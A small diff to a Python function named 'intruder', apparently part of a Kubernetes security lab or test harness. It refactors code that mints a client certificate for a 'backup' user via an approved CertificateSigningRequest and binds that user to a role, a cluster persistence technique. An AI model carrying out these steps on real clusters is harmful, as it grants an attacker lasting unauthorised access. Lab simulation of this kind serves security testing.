@@ -84,9 +84,10 @@ def intruder(lab: Lab) -> None:
     # A certificate, and what is done with it
     private = lab.home / "own.key"
     ask = run("openssl", "req", "-new", "-newkey", "rsa:2048", "-nodes", "-keyout", str(private), "-subj", "/CN=backup")
-    as_(helper, "create", "-f", "-", stdin=_yaml(obj("certificates.k8s.io/v1", "CertificateSigningRequest", "backup", spec={
+    request = obj("certificates.k8s.io/v1", "CertificateSigningRequest", "backup", spec={
         "request": base64.b64encode(ask.encode()).decode(), "signerName": "kubernetes.io/kube-apiserver-client",
-        "usages": ["client auth"]})))  # fmt: skip
+        "usages": ["client auth"]})  # fmt: skip
+    as_(helper, "create", "-f", "-", stdin=_yaml(request))
     as_(helper, "certificate", "approve", "backup")
     as_(helper, "apply", "-f", "-", stdin=_yaml(binding("backup", "User", "backup")))
     time.sleep(3)
